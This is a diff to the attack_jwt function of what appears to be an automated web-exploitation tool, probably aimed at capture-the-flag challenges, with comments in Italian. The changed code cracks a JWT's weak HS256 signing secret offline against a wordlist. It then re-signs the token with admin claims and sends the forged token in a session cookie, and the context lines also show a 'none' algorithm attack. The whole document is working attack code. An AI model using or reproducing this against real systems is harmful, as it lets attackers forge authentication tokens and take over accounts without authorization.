@@ -1183,17 +1183,26 @@ def attack_jwt(start, got):
         grab(jb, f"jwt none {c.name}")
         if got:
             return got
-        # HS256 a chiave debole: rifirma con una piccola lista di segreti comuni
-        # (+ l'host). Tipologia: Admin's secret.
-        head = _b64url(b'{"alg":"HS256","typ":"JWT"}')
-        for sec in list(_JWT_SECRETS) + [urllib.parse.urlsplit(start).hostname or ""]:
-            if not sec:
-                continue
-            sig = _b64url(hmac.new(sec.encode(), (head + "." + body).encode(),
+        # HS256 a chiave debole: CRACCA il secret in locale sul token originale
+        # (nessuna richiesta), poi un solo invio col token rifirmato. (Admin's secret)
+        host = urllib.parse.urlsplit(start).hostname or ""
+        parts = (c.value or "").split(".")
+        cracked = None
+        if len(parts) == 3:
+            signing = parts[0] + "." + parts[1]
+            for sec in _sign_wordlist(host):
+                if _b64url(hmac.new(sec.encode(), signing.encode(),
+                                    "sha256").digest()) == parts[2]:
+                    cracked = sec
+                    break
+        if cracked:
+            print(f"      [AUTO] SECRET JWT trovato: '{cracked}' -> rifirmo con claim admin")
+            head = _b64url(b'{"alg":"HS256","typ":"JWT"}')
+            sig = _b64url(hmac.new(cracked.encode(), (head + "." + body).encode(),
                                    "sha256").digest())
             tok = head + "." + body + "." + sig
             _, _, jb, _ = http(start, headers={"Cookie": _cookie_header(c.name, tok)},
-                               note=f"JWT HS256 '{sec}': {c.name}")
+                               note=f"JWT HS256 (secret='{cracked}'): {c.name}")
             grab(jb, f"jwt HS256 {c.name}")
             if got:
                 return got
